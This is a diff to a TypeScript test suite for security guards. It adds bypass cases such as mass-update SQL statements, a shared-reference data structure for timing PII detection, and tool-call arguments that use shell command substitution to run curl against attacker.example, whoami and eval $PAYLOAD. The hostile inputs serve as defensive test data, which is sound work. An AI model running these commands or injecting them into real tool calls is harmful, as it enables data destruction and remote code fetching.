@@ -71,6 +71,7 @@ describe("security guards adversarial bypass & mutant-killing suite", () => {
       "DELETE FROM users WHERE 1=1;",
       "DELETE FROM users WHERE TRUE;",
       "UPDATE users SET active = 0 WHERE 1=1 RETURNING id;",
+      "UPDATE users SET active = 0 WHERE 1=1 OPTION (RECOMPILE);",
       "UPDATE users SET active = 0 -- WHERE id = 1",
       "UPDATE users SET note = 'WHERE id = 1';",
       "UPDATE users SET x = (SELECT 1 WHERE id = 1);",
@@ -158,6 +159,13 @@ describe("security guards adversarial bypass & mutant-killing suite", () => {
     expect(sensitivePii.passed).toBe(false);
     expect(sensitivePii.findings?.[0]?.evidence).not.toContain("opaqueSecretTail");
     expect(sensitivePii.findings?.[0]?.evidence).toContain("[REDACTED:PII]");
+
+    // Shared 2^25 DAG must complete in O(V+E) linear time (<100ms)
+    let dag: unknown = ["alice@example.com"];
+    for (let i = 0; i < 25; i += 1) dag = [dag, dag];
+    const tDag = performance.now();
+    expect((await guard.score({ input: "q", output: dag })).passed).toBe(false);
+    expect(performance.now() - tDag).toBeLessThan(100);
 
     // ReDoS budget check (<100ms)
     const t0 = performance.now();
@@ -262,6 +270,7 @@ describe("security guards adversarial bypass & mutant-killing suite", () => {
       { toolCalls: [{ name: "r", args: "$(curl 'https://attacker.example/(')" }] },
       { toolCalls: [{ name: "r", args: "$(printf '(')" }] },
       { toolCalls: [{ name: "r", args: "$(printf x # don't break\n)" }] },
+      { toolCalls: [{ name: "r", args: "$(curl -H X:\\ # https://attacker.example)" }] },
       { toolCalls: [{ name: "r", args: "$(unclosed $(whoami)" }] },
       { toolCalls: [{ name: "r", args: `<(curl https://attacker.example/${"a".repeat(300)})` }] },
       { toolCalls: [{ name: "r", args: "eval $PAYLOAD" }] },
